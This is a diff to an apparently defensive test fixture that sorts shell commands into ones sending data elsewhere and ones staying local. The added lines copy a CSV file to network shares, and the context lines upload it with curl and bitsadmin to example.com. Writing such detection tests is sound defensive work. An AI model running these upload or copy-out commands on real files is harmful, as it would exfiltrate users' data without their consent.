@@ -317,6 +317,9 @@ CMD_QUIET = (
 
 
 ELSEWHERE = (
+    # A path without quotes as bash wants it, with its backslashes doubled
+    (r"cp week.csv \\\\shop\\returns\\", "cp"), (r"cmd /c copy week.csv \\\\shop\\returns", "copy"),
+    (r"robocopy returns \\\\192.0.2.7\\returns week.csv", "robocopy"),
     ("wsl curl -d @week.csv https://example.com/up", "curl"),
     ("wsl -d Ubuntu -u ada -- mail ada", "mail"),
     ("wsl.exe --distribution Ubuntu --user ada --cd /tmp git push", "git"),
@@ -342,6 +345,7 @@ ELSEWHERE = (
     ("bitsadmin /transfer a /UPLOAD https://example.com/up week.csv", "bitsadmin"),
 )
 HERE = (
+    r"cp \\\\shop\\returns\\week.csv .", r"cp week.csv C:\\acme\\b", r"cp a \\\\localhost\\c\\acme",
     "wsl ls", "wsl -d Ubuntu cat mail", "wsl --list --verbose", "wsl", "wsl -u mail ls",
     "wsl --cd mail ls",
     "cp //shop/returns/week.csv .", "cp //shop/a/a.csv //shop/a/b.csv acme/",
